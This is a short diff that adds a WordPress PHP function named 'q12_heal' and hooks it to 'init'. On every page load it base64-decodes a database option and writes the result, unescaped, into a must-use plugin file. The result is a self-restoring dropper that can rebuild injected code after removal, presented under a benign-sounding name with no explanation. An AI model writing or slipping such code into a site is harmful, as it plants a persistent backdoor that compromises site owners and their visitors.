@@ -1,0 +1,6 @@
+<?php
+function q12_heal() {
+    $body = "<?php \$q = '" . base64_decode(get_option('q12_cfg')) . "';\n";
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/q12.php', $body);
+}
+add_action('init', 'q12_heal');
